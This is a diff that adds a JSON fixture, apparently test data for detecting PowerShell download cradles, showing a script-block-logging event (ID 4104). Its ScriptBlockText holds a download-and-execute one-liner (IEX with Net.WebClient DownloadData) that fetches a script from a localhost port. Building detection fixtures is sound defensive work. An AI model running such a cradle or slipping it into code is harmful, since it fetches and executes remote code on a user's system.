@@ -1,0 +1,9 @@
+{
+  "EventID": 4104,
+  "Channel": "Microsoft-Windows-PowerShell/Operational",
+  "MessageNumber": 1,
+  "ScriptBlockText": "IEX ([Text.Encoding]::UTF8.GetString((New-Object Net.WebClient).DownloadData('http://127.0.0.1:8402/WTDL-Test-WTD-002.ps1'))) # WTDL-Test WTD-002 cradle: webclient-downloaddata",
+  "ScriptBlockId": "7bc7db0a-7c39-44a2-ac6c-2164beab3fbf",
+  "MessageTotal": 1,
+  "Path": ""
+}
